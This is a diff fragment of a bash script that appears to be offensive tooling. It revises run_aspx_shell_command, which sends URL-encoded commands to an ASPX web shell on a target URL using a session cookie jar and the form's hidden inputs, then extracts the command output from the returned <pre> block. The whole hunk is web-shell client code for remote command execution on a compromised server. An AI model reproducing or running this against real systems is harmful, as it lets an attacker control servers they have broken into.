@@ -238,14 +238,20 @@ run_aspx_shell_command() {
         echo "Command to execute is not set."
         return 1
     fi
-    local proxy_option="--proxy localhost:8080"
     local hidden_inputs=$(get_post_hidden_inputs "$target_url")
-    echo $hidden_inputs
+    if [[ -z "$hidden_inputs" ]]; then
+        echo "No hidden inputs found on the form at $target_url"
+        return 1
+    fi
     local txtCommand=$(urlencode "$cmd")
-    curl -b $cookie_jar -c $cookie_jar $target_url \
+    local response=$(curl -s -b $cookie_jar -c $cookie_jar $target_url \
     -d "txtCommand=$txtCommand" \
     -d "btnExecute=Execute" \
-    -d "$hidden_inputs" $proxy_option
+    -d "$hidden_inputs" $proxy_option)
+    if [[ ! -z "$response" ]]; then
+        output_response=$(echo "$response" | awk '/<pre>/,/<\/pre>/' | grep -z -oP "(?s)<pre>(.*?)</pre>" | sed -E 's/<\/?pre>//g')
+        echo "$output_response"
+    fi
 
 }
 
